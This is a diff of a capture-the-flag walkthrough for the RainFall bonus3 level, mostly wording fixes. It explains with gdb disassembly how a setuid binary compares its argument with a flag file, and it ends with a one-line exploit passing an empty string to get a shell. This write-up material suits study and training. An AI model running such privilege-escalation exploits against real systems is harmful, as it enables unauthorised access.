@@ -19,7 +19,7 @@ bonus3@RainFall:~$ ls -l
 total 8
 -rwsr-s---+ 1 end users 5595 Mar  6  2016 bonus3
 ```
-It first open `/home/user/bonus3/bonus3` file in readonly mode
+It first open `/home/user/bonus3/bonus3` file in read only mode
 ```gdb
    [...]
    0x08048502 <+14>:	mov    edx,0x80486f0 // "r"
@@ -29,13 +29,13 @@ It first open `/home/user/bonus3/bonus3` file in readonly mode
    0x08048513 <+31>:	call   0x8048410 <fopen@plt>
    [...]
 ```
-Then checks if return `fd` is not equals to 0 and that binary was runned with one argument. Otherwise it return -1.
+Then checks if return `fd` is not equals to 0 and that binary was run with one argument. Otherwise it return -1.
 ```gdb
    0x08048533 <+63>:	cmp    DWORD PTR [esp+0x9c],0x0
    [...]
    0x0804853d <+73>:	cmp    DWORD PTR [ebp+0x8],0x2
 ```
-Once, preliminary checks are passed it calls `fread` which reads 66 bytes (length of flag) from the stream pointed to by `fd` storing them at the location pointed by `edx`.
+Once, preliminary checks are passed it calls `fread()` which reads 66 bytes (length of flag) from the stream pointed to by `fd` storing them at the location pointed by `edx`.
 ```gdb
    [...]
    0x0804854d <+89>:	lea    eax,[esp+0x18]
@@ -59,8 +59,8 @@ Then, `av[1]` is compared to stored bytes on `$esp+0x9c` and if two strings are 
    0x080485da <+230>:	call   0x80483b0 <strcmp@plt>
    [...]
 ```
-The issue commes from comparaison.
 
+Exploit and log on to the next level.
 ```sh
 bonus3@RainFall:~$ ./bonus3 "$(echo -en '\x00')"
 $ id
